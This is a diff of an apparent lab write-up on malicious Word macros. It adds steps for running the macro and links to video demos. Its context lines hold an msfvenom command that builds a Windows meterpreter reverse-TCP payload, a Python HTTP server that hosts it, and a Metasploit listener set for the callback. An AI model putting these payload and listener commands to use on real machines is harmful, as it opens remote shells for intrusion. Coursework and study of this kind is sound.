@@ -73,6 +73,10 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=6666 -f ex
 cd ~/Desktop
 python3 -m http.server 8000
 ```
+After the connection is set up, go to your Word macro tab and click the green arrow button.
+## VIDEO DEMO: Macro execution and download
+https://github.com/user-attachments/assets/1aa96476-b4f8-4428-9cb2-6ad193a68e25
+
 Set up Metasploit listener:
 ```
 msfconsole -q
@@ -83,9 +87,10 @@ set LHOST 10.0.17.39
 set LPORT 6666
 exploit -j
 ```
-
-## VIDEO DEMO: Macro execution and download 
+After your listener is set up, repeat the steps for hosting the RAT. 
 ## VIDEO DEMO: Meterpreter session establishment
+
+https://github.com/user-attachments/assets/f30c4a21-d52c-4305-9f33-47557a74b832
 
 ## Tech Journal Submission
 ### How does the macro achieve code execution?
